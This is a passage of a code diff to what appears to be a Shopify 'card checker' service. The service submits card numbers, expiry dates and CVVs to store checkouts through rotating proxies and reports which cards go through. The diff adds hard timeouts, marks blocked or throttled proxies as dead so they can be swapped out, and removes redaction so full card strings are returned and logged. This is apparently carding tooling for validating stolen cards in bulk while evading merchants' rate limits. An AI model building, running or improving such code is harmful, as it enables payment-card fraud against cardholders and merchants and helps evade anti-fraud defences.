             except json.JSONDecodeError:
                 if _looks_like_connection_error(submit_text) or looks_like_block_or_throttle(submit_text):
-                    return False, "PROXY_BLOCKED", gateway, final_total, currency
+                    return False, "Change Proxy", gateway, final_total, currency
                 real_err = extract_real_error_from_text(submit_text)
                 return False, real_err or "Bad submit response", gateway, final_total, currency
             if "errors" in sjr:
@@ -2813,8 +2886,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     final_text = '{"errors":[{"message":"poll timeout"}]}'
                     response = None
 
-                if final_text == "PROXY_BLOCKED":
-                    return False, "PROXY_BLOCKED", gateway, total_price, currency
+                if final_text == "Change Proxy":
+                    return False, "Change Proxy", gateway, total_price, currency
                 if response is not None and response.status_code == 429:
                     await asyncio.sleep(_throttle_wait(response, RECEIPT_POLL_DELAY))
                     continue
@@ -2828,7 +2901,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     pj = json.loads(final_text)
                 except json.JSONDecodeError:
                     if _looks_like_connection_error(final_text):
-                        return False, "PROXY_BLOCKED", gateway, total_price, currency
+                        return False, "Change Proxy", gateway, total_price, currency
                     # Non-JSON response — only then check for actual CAPTCHA
                     if is_captcha_required(final_text):
                         return False, "CARD_DECLINED", gateway, total_price, currency
@@ -2895,7 +2968,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
         err_str = str(e)
         print(f"{tag} EXC {type(e).__name__}: {err_str[:200]}")
         if _looks_like_connection_error(err_str):
-            return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
+            return False, "Change Proxy", gateway, variant_price_fallback, currency
         if not any(x in err_str.lower() for x in
                    ("clientresponseerror", "contenten", "brotli", "timeout")):
             traceback.print_exc()
@@ -2942,7 +3015,7 @@ def shopify_checker():
         except ValueError as e:
             return _pretty({"error": str(e), "Status": False}, 400)
 
-        print(f"\n[REQ] 🚀 site={site} cc=[redacted] proxy={bool(proxy_str)} variant={variant_id}")
+        print(f"\n[REQ] 🚀 site={site} cc={cc[:6]}*** proxy={bool(proxy_str)} variant={variant_id}")
 
         # Per-proxy key: serialize checks that share the same proxy IP so a
         # single IP never exceeds Shopify's rate limit. Distinct proxies run
@@ -2954,40 +3027,49 @@ def shopify_checker():
         if _proxy_is_dead(_pkey):
             elapsed = time.time() - start
             return _pretty({
-                "CC": "[redacted-card]", "Currency": "USD", "Gateway": "UNKNOWN",
-                "Price": 0.0, "Proxy": "provided" if proxy_str else "direct",
+                "Gateway": "UNKNOWN", "Price": 0.0, "Currency": "USD",
                 "PriceUSD": 0.0, "FXRate": 1.0, "FXLive": True,
-                "Response": "PROXY_BLOCKED (cooling down)", "Status": False,
-                "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
+                "Response": "Change Proxy (cooling down)", "Status": False,
+                "cc": cc_string, "Time": f"{elapsed:.2f}s",
             })
 
-        _psem = _proxy_sem(_pkey)
-
+        # NOTE: per-proxy semaphore REMOVED — it deadlocked when a hung
+        # process_card never released it (threads piled up holding the lock →
+        # 0/452 forever). We now rely on the GLOBAL cap + a hard task cancel.
         loop = asyncio.new_event_loop()
         try:
-            # Global cap (protects the box) + per-proxy cap (protects each IP
-            # from Shopify rate-limiting).
             _CHECK_SEMAPHORE.acquire()
             try:
-                _psem.acquire()
+                _CARD_HARD_TIMEOUT = float(os.environ.get("CARD_HARD_TIMEOUT", "110"))
+                _task = loop.create_task(
+                    process_card(cc, mes, ano, cvv, site, variant_id, proxy_str))
+                # Hard wall-clock cancel — fires even if process_card stops
+                # yielding (blocking curl call), because call_later runs the
+                # cancel on the loop's own timer.
+                loop.call_later(_CARD_HARD_TIMEOUT, _task.cancel)
                 try:
-                    success, message, gateway, price, currency = loop.run_until_complete(
-                        process_card(cc, mes, ano, cvv, site, variant_id, proxy_str))
-                    # If the result is a throttle/block/no-token signal, mark
-                    # this proxy dead so it isn't reused until cooldown.
-                    _u = str(message or "").upper()
-                    if (not success) and any(k in _u for k in (
-                        "PROXY_BLOCKED", "NO TOKEN", "RATE-LIMIT", "THROTTLE",
-                        "TIMEOUT", "IP BLOCKED", "SERVER DISCONNECT",
-                        "FAILED TO GET CHECKOUT URL", "FAILED TO GET SESSION TOKEN",
-                        "TOO SLOW",
-                    )):
-                        _proxy_mark_dead(_pkey)
-                finally:
-                    _psem.release()
+                    success, message, gateway, price, currency = loop.run_until_complete(_task)
+                except (asyncio.CancelledError, asyncio.TimeoutError):
+                    success, message, gateway, price, currency = (
+                        False, "Change Proxy (timeout)", "UNKNOWN", 0.0, "USD")
+                _u = str(message or "").upper()
+                if (not success) and any(k in _u for k in (
+                    "CHANGE PROXY", "NO TOKEN", "RATE-LIMIT", "THROTTLE",
+                    "TIMEOUT", "IP BLOCKED", "SERVER DISCONNECT",
+                    "FAILED TO GET CHECKOUT URL", "FAILED TO GET SESSION TOKEN",
+                    "TOO SLOW",
+                )):
+                    _proxy_mark_dead(_pkey)
             finally:
                 _CHECK_SEMAPHORE.release()
         finally:
+            try:
+                # cancel any lingering tasks then close
+                for _t in asyncio.all_tasks(loop):
+                    _t.cancel()
+                loop.run_until_complete(asyncio.sleep(0))
+            except Exception:
+                pass
             loop.close()
 
         elapsed = time.time() - start
@@ -2999,20 +3081,17 @@ def shopify_checker():
         price_usd, fx_rate, fx_live = to_usd(pf, currency)
         print(f"[REQ] 🏁 {elapsed:.2f}s | {clean} | {pf} {currency} (~${price_usd} USD) | status={success}")
         return _pretty({
-            "CC": "[redacted-card]", "Currency": currency, "Gateway": gateway,
-            "Price": pf, "Proxy": "provided" if proxy_str else "direct",
+            "Gateway": gateway, "Price": pf, "Currency": currency,
             "PriceUSD": price_usd, "FXRate": fx_rate, "FXLive": fx_live,
             "Response": clean, "Status": success,
-            "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
+            "cc": cc_string, "Time": f"{elapsed:.2f}s",
         })
     except Exception as e:
         elapsed = time.time() - start
         return _pretty({
             "error": str(e), "Status": False, "Gateway": "UNKNOWN",
-            "CC": "[redacted-card]", "Currency": "USD", "Price": 0.0,
-            "Proxy": "provided" if request.args.get("proxy") else "direct",
-            "Response": f"ERROR: {str(e)}",
-            "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
+            "Price": 0.0, "Currency": "USD", "Response": f"ERROR: {str(e)}",
+            "cc": request.args.get("cc", ""), "Time": f"{elapsed:.2f}s",
         }, 500)
 
 
@@ -3076,8 +3155,8 @@ if __name__ == "__main__":
     import logging
     logging.getLogger("werkzeug").setLevel(logging.ERROR)
 
-    port = 5000
-    host = "0.0.0.0"
+    port = int(os.environ.get("PORT", 5000))
+    host = os.environ.get("HOST", "0.0.0.0")
 
     uv_status = "active" if "uvloop" in sys.modules else "inactive"
     print("=" * 70)
@@ -3092,7 +3171,7 @@ if __name__ == "__main__":
     print("=" * 70)
 
     try:
-        app.run(host="0.0.0.0", port=5000, debug=False)
+        app.run(host=host, port=port, debug=False, threaded=True, use_reloader=False)
     except OSError as e:
         if "Address already in use" in str(e):
             print(f"\n[FATAL] Port {port} occupied — fuser -k {port}/tcp")
